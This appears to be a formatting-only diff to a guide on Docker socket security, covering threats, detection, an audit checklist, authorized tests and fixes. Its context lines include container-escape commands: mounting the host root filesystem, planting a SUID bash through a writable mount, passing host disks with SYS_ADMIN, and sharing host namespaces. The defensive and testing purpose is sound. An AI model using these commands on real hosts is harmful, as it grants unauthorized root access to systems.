@@ -12,6 +12,7 @@ A comprehensive guide for understanding, testing, and defending against Docker s
 ## When to Use This Skill
 
 Use this skill when:
+
 - You need to audit Docker container security configurations
 - You're performing authorized penetration testing on Docker environments
 - You want to understand how Docker socket access can lead to privilege escalation
@@ -22,6 +23,7 @@ Use this skill when:
 ## Understanding the Threat Model
 
 Docker socket access (`/var/run/docker.sock`) is essentially root access to the host system. An attacker with socket access can:
+
 - Start privileged containers
 - Mount host filesystems
 - Access host devices
@@ -33,6 +35,7 @@ Docker socket access (`/var/run/docker.sock`) is essentially root access to the 
 ### 1. Filesystem Mount Attacks
 
 #### Mount Host Root
+
 ```bash
 # Mount entire host filesystem into container
 docker run -v /:/host -it <image> /bin/bash
@@ -40,6 +43,7 @@ docker run -v /:/host -it <image> /bin/bash
 ```
 
 #### Mount Specific Directories
+
 ```bash
 # Mount writable directory and create SUID binary
 docker run -v /tmp:/host -it <image> /bin/bash
@@ -50,6 +54,7 @@ chmod 4755 /host/bash
 ```
 
 #### Mount Device Disks
+
 ```bash
 # Mount host disk device
 docker run --device=/dev/sda1 --cap-add=SYS_ADMIN -it <image> /bin/bash
@@ -100,6 +105,7 @@ docker run --pid=host --uts=host --userns=host --cgroupns=host -it <image> /bin/
 ## Detection & Enumeration
 
 ### Check for Docker Socket Access
+
 ```bash
 # Check if socket exists and is accessible
 ls -la /var/run/docker.sock
@@ -112,6 +118,7 @@ mount | grep docker
 ```
 
 ### Identify Writable Directories
+
 ```bash
 # Find writable directories on host
 find / -writable -type d 2>/dev/null
@@ -121,6 +128,7 @@ mount | grep -v "nosuid"
 ```
 
 ### Enumerate Container Capabilities
+
 ```bash
 # Check current container capabilities
 cat /proc/self/status | grep Cap
@@ -130,6 +138,7 @@ docker inspect <container_id> | grep -A 20 HostConfig
 ```
 
 ### Find Mount Points
+
 ```bash
 # List all mounts
 mount | grep -E "(host|container)"
@@ -203,6 +212,8 @@ docker run --pids-limit=100 -it <image> /bin/bash
 ## Security Audit Checklist
 
 ### Pre-Deployment
+
+
 - [ ] Docker socket permissions are restricted (660, root:docker)
 - [ ] Containers run as non-root users
 - [ ] Unnecessary capabilities are dropped
@@ -213,6 +224,8 @@ docker run --pids-limit=100 -it <image> /bin/bash
 - [ ] No-new-privileges flag is set
 
 ### Runtime Monitoring
+
+
 - [ ] Monitor for privileged container creation
 - [ ] Alert on socket access from untrusted processes
 - [ ] Log container escape attempts
@@ -221,6 +234,8 @@ docker run --pids-limit=100 -it <image> /bin/bash
 - [ ] Watch for namespace sharing
 
 ### Incident Response
+
+
 - [ ] Identify compromised containers
 - [ ] Check for host filesystem mounts
 - [ ] Review container capabilities
@@ -231,6 +246,7 @@ docker run --pids-limit=100 -it <image> /bin/bash
 ## Testing Procedures (Authorized Only)
 
 ### Test 1: Socket Access Verification
+
 ```bash
 # Verify you can access the socket
 docker ps
@@ -240,6 +256,7 @@ docker run --rm alpine echo "test"
 ```
 
 ### Test 2: Mount Attack Simulation
+
 ```bash
 # Attempt to mount host filesystem
 docker run -v /:/host --rm alpine ls /host/
@@ -249,6 +266,7 @@ ls /host/etc/ 2>/dev/null && echo "Mount successful" || echo "Mount blocked"
 ```
 
 ### Test 3: Privileged Container Test
+
 ```bash
 # Try to run privileged container
 docker run --privileged --rm alpine id
@@ -257,6 +275,7 @@ docker run --privileged --rm alpine id
 ```
 
 ### Test 4: Capability Test
+
 ```bash
 # Test capability addition
 docker run --cap-add=SYS_ADMIN --rm alpine capsh --print
@@ -267,7 +286,7 @@ docker run --cap-add=SYS_ADMIN --rm alpine capsh --print
 ## Common Misconfigurations
 
 | Misconfiguration | Risk | Fix |
-|-----------------|------|-----|
+| -----------------|------|-----|
 | Socket world-readable | High | chmod 660 /var/run/docker.sock |
 | Containers run as root | High | --user 1000:1000 |
 | --privileged flag | Critical | Remove flag, use specific capabilities |
